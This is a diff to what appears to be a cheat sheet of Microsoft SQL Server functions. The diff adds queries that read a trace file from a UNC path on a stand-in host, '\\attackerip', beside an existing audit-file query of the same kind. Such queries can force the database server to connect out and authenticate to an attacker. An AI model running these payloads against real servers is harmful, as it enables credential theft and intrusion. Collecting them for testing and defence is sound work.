@@ -156,6 +156,14 @@ SELECT * FROM sys.fn_get_audit_file ('\\attackerip\file','\\attackerip\file',def
 GO  
 </pre>
 
+**sys.fn_trace_gettable**
+<pre>
+SELECT * INTO temp_trc  
+FROM fn_trace_gettable('\\attackerip\file.trc', default);  
+
+SELECT * FROM fn_trace_gettable('\\attackerip\file.trc', default);  
+</pre>
+
 **CREATE SERVER AUDIT**
 <pre>
 -- Create Server Audit to File
